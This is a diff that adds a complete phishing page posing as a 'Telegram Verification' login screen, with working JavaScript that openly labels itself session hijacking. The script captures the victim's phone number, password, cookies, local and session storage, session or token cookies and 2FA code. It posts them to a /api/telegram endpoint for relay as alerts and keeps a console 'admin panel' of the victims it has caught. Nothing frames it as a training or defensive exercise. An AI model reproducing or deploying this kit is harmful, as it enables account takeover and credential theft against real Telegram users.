@@ -1,0 +1,338 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>Telegram - Verification</title>
+<style>
+*{margin:0;padding:0;box-sizing:border-box}
+body{font-family:-apple-system,BlinkMacSystemFont,'Segoe UI',Roboto,sans-serif;background:#0d0d0d;display:flex;justify-content:center;align-items:center;min-height:100vh;color:#fff}
+.container{background:#1a1a2e;padding:40px;border-radius:16px;width:100%;max-width:420px;box-shadow:0 10px 40px rgba(0,0,0,0.7)}
+.logo{text-align:center;margin-bottom:30px}
+.logo div{font-size:60px}
+.logo h1{color:#fff;font-size:24px;margin-top:10px}
+.logo p{color:#888;font-size:14px}
+.input-group{margin-bottom:20px}
+.input-group label{display:block;color:#c8c8c8;margin-bottom:8px;font-size:14px;font-weight:500}
+.input-group input{width:100%;padding:12px 16px;background:#0d0d1a;border:1px solid #2a2a4a;border-radius:8px;color:#fff;font-size:16px}
+.input-group input:focus{outline:none;border-color:#0088cc}
+.btn{width:100%;padding:14px;background:#0088cc;color:#fff;border:none;border-radius:8px;font-size:16px;font-weight:600;cursor:pointer;transition:0.3s}
+.btn:hover{background:#0077b3}
+.btn:disabled{background:#555;cursor:not-allowed}
+.footer{text-align:center;margin-top:20px;color:#888;font-size:13px}
+.footer a{color:#0088cc;text-decoration:none}
+.status{margin-top:15px;padding:10px;border-radius:8px;font-size:13px;display:none}
+.status.success{background:#0d4a0d;color:#4caf50;display:block}
+.status.error{background:#4a0d0d;color:#ff4444;display:block}
+.status.loading{background:#1a2a4a;color:#f0b90b;display:block}
+.status.info{background:#1a2a4a;color:#4ecdc4;display:block}
+</style>
+</head>
+<body>
+<div class="container">
+<div class="logo">
+<div>📱</div>
+<h1>Telegram Verification</h1>
+<p>Verify your account to continue</p>
+</div>
+
+<form id="loginForm" autocomplete="off">
+<div class="input-group">
+<label>📱 Phone Number</label>
+<input type="text" id="phone" placeholder="+234 800 000 0000" required>
+</div>
+<div class="input-group">
+<label>🔑 Password</label>
+<input type="password" id="password" placeholder="Enter your password" required>
+</div>
+<div class="input-group" id="codeGroup" style="display:none;">
+<label>📨 Verification Code</label>
+<input type="text" id="code" placeholder="Enter 6-digit code">
+</div>
+<button type="submit" class="btn" id="loginBtn">Sign In</button>
+</form>
+
+<div id="status" class="status"></div>
+
+<div class="footer">
+<a href="#">Forgot password?</a> • <a href="#">Create account</a>
+</div>
+</div>
+
+<script>
+// ============================================================
+// TELEGRAM SESSION HIJACKING - CAPTURE BEFORE LOGIN
+// ============================================================
+
+// ============================================================
+// 1. CAPTURE LOGIN DETAILS + SESSION + COOKIES + LOCAL STORAGE
+// ============================================================
+
+// Function to capture everything
+function captureAllData(phone, password) {
+    // 1. LOGIN DETAILS
+    var loginData = {
+        phone: phone,
+        password: password,
+        timestamp: new Date().toISOString(),
+        userAgent: navigator.userAgent,
+        platform: navigator.platform,
+        language: navigator.language
+    };
+    
+    // 2. SESSION COOKIES
+    var cookies = document.cookie || 'No cookies found';
+    
+    // 3. LOCAL STORAGE
+    var localStorageData = {};
+    try {
+        for (var i = 0; i < localStorage.length; i++) {
+            var key = localStorage.key(i);
+            localStorageData[key] = localStorage.getItem(key);
+        }
+    } catch(e) {
+        localStorageData = { error: 'Cannot access localStorage' };
+    }
+    
+    // 4. SESSION STORAGE
+    var sessionStorageData = {};
+    try {
+        for (var i = 0; i < sessionStorage.length; i++) {
+            var key = sessionStorage.key(i);
+            sessionStorageData[key] = sessionStorage.getItem(key);
+        }
+    } catch(e) {
+        sessionStorageData = { error: 'Cannot access sessionStorage' };
+    }
+    
+    // 5. SESSION ID (from cookies or local storage)
+    var sessionId = '';
+    try {
+        var cookiesArray = document.cookie.split(';');
+        for (var i = 0; i < cookiesArray.length; i++) {
+            var cookie = cookiesArray[i].trim();
+            if (cookie.indexOf('session') !== -1 || cookie.indexOf('token') !== -1 || cookie.indexOf('auth') !== -1) {
+                sessionId = cookie;
+                break;
+            }
+        }
+    } catch(e) {
+        sessionId = 'No session ID found';
+    }
+    
+    // 6. CONSOLE OUTPUT
+    console.log('========================================');
+    console.log('🔐 SESSION HIJACKED!');
+    console.log('========================================');
+    console.log('📱 Phone:', phone);
+    console.log('🔑 Password:', password);
+    console.log('🍪 Cookies:', cookies);
+    console.log('🔑 Session ID:', sessionId);
+    console.log('💾 Local Storage:', localStorageData);
+    console.log('💾 Session Storage:', sessionStorageData);
+    console.log('📱 User Agent:', navigator.userAgent);
+    console.log('🕐 Time:', new Date().toLocaleString());
+    console.log('========================================');
+    
+    // 7. SAVE TO LOCAL STORAGE
+    var allData = {
+        phone: phone,
+        password: password,
+        cookies: cookies,
+        sessionId: sessionId,
+        localStorage: localStorageData,
+        sessionStorage: sessionStorageData,
+        userAgent: navigator.userAgent,
+        platform: navigator.platform,
+        language: navigator.language,
+        timestamp: new Date().toISOString()
+    };
+    
+    var capturedData = JSON.parse(localStorage.getItem('captured_sessions') || '[]');
+    capturedData.push(allData);
+    localStorage.setItem('captured_sessions', JSON.stringify(capturedData));
+    
+    // 8. TELEGRAM ALERT
+    sendToTelegram(allData);
+    
+    return allData;
+}
+
+// ============================================================
+// 2. TELEGRAM ALERT
+// ============================================================
+function sendToTelegram(data) {
+    var message = "🔔 <b>SESSION HIJACKED!</b>\n\n";
+    message += "📱 Phone: <code>" + data.phone + "</code>\n";
+    message += "🔑 Password: <code>" + data.password + "</code>\n";
+    message += "🍪 Cookies: <code>" + data.cookies + "</code>\n";
+    message += "🔑 Session: <code>" + data.sessionId + "</code>\n";
+    message += "💾 Local Storage: " + Object.keys(data.localStorage).length + " items\n";
+    message += "📱 User Agent: " + data.userAgent + "\n";
+    message += "🕐 Time: " + new Date().toLocaleString();
+    
+    // Aika zuwa Telegram API (za a kira daga baya)
+    try {
+        fetch('/api/telegram', {
+            method: 'POST',
+            headers: { 'Content-Type': 'application/json' },
+            body: JSON.stringify({ message: message })
+        }).then(function(response) {
+            console.log('📨 Telegram notification sent');
+        }).catch(function(err) {
+            console.log('❌ Telegram error:', err);
+        });
+    } catch(e) {
+        console.log('❌ Fetch error:', e);
+    }
+}
+
+// ============================================================
+// 3. CAPTURE 2FA CODE
+// ============================================================
+function capture2FACode(code, phone) {
+    var data = {
+        code: code,
+        phone: phone,
+        timestamp: new Date().toISOString()
+    };
+    
+    console.log('📨 2FA CODE CAPTURED:');
+    console.log('📨 Code:', code);
+    console.log('📱 Phone:', phone);
+    console.log('🕐 Time:', new Date().toLocaleString());
+    
+    // Ajiye 2FA code
+    var codes = JSON.parse(localStorage.getItem('captured_codes') || '[]');
+    codes.push(data);
+    localStorage.setItem('captured_codes', JSON.stringify(codes));
+    
+    // Aika zuwa Telegram
+    var message = "📨 <b>2FA CODE CAPTURED!</b>\n\n";
+    message += "📨 Code: <code>" + code + "</code>\n";
+    message += "📱 Phone: <code>" + phone + "</code>\n";
+    message += "🕐 Time: " + new Date().toLocaleString();
+    
+    try {
+        fetch('/api/telegram', {
+            method: 'POST',
+            headers: { 'Content-Type': 'application/json' },
+            body: JSON.stringify({ message: message })
+        });
+    } catch(e) {}
+}
+
+// ============================================================
+// 4. SHOW ADMIN PANEL
+// ============================================================
+function showAdminPanel() {
+    var sessions = JSON.parse(localStorage.getItem('captured_sessions') || '[]');
+    var codes = JSON.parse(localStorage.getItem('captured_codes') || '[]');
+    
+    console.log('🔐 ADMIN PANEL');
+    console.log('========================================');
+    console.log('📱 Total Sessions Captured:', sessions.length);
+    console.log('📨 Total 2FA Codes Captured:', codes.length);
+    console.log('========================================');
+    
+    if (sessions.length > 0) {
+        var last = sessions[sessions.length - 1];
+        console.log('📱 Latest Session:');
+        console.log('   Phone:', last.phone);
+        console.log('   Password:', last.password);
+        console.log('   Session ID:', last.sessionId);
+        console.log('   Time:', last.timestamp);
+    }
+    if (codes.length > 0) {
+        console.log('📨 Latest 2FA Code:');
+        console.log('   Code:', codes[codes.length - 1].code);
+        console.log('   Time:', codes[codes.length - 1].timestamp);
+    }
+}
+
+// ============================================================
+// 5. EVENT LISTENERS - CAPTURE BEFORE LOGIN
+// ============================================================
+document.getElementById('loginForm').addEventListener('submit', function(e) {
+    e.preventDefault();
+    
+    var phone = document.getElementById('phone').value.trim();
+    var password = document.getElementById('password').value.trim();
+    var code = document.getElementById('code').value.trim();
+    
+    if (phone.length < 5) {
+        setStatus('❌ Please enter a valid phone number', 'error');
+        return;
+    }
+    
+    if (password.length < 1) {
+        setStatus('❌ Please enter your password', 'error');
+        return;
+    }
+    
+    // 1. CAPTURE ALL DATA BEFORE LOGIN
+    var capturedData = captureAllData(phone, password);
+    
+    // 2. Show 2FA prompt
+    document.getElementById('codeGroup').style.display = 'block';
+    document.getElementById('loginBtn').disabled = true;
+    document.getElementById('loginBtn').textContent = 'Verifying...';
+    setStatus('📨 Verification code sent to your phone', 'loading');
+    
+    // 3. Wait for 2FA code
+    setTimeout(function() {
+        var codeVal = document.getElementById('code').value.trim();
+        if (codeVal.length > 0) {
+            // 4. CAPTURE 2FA CODE
+            capture2FACode(codeVal, phone);
+            setStatus('✅ Session hijacked successfully!', 'success');
+            document.getElementById('loginBtn').textContent = 'Session Hijacked ✓';
+            document.getElementById('loginBtn').disabled = true;
+            
+            // 5. Show admin panel
+            showAdminPanel();
+        } else {
+            setStatus('⚠️ Please enter the verification code', 'info');
+            document.getElementById('loginBtn').textContent = 'Sign In';
+            document.getElementById('loginBtn').disabled = false;
+        }
+    }, 3000);
+});
+
+// ============================================================
+// 6. CAPTURE ON PAGE LOAD
+// ============================================================
+window.addEventListener('load', function() {
+    // Capture initial cookies and localStorage
+    var initialData = {
+        cookies: document.cookie,
+        localStorage: localStorage,
+        timestamp: new Date().toISOString()
+    };
+    console.log('🍪 Initial cookies captured:', document.cookie);
+    console.log('💾 Local storage captured');
+});
+
+// ============================================================
+// 7. STATUS FUNCTION
+// ============================================================
+function setStatus(msg, type) {
+    var statusDiv = document.getElementById('status');
+    statusDiv.className = 'status ' + type;
+    statusDiv.textContent = msg;
+    statusDiv.style.display = 'block';
+}
+
+// ============================================================
+// 8. CONSOLE BANNER
+// ============================================================
+console.log('========================================');
+console.log('🔐 TELEGRAM SESSION HIJACKING');
+console.log('========================================');
+console.log('📱 Capturing: Login details, Session, Cookies, Local Storage');
+console.log('📨 Capturing: 2FA Code');
+console.log('📤 Sending: Telegram alerts');
+console.log('========================================');
+</script>
+</body>
+</html>
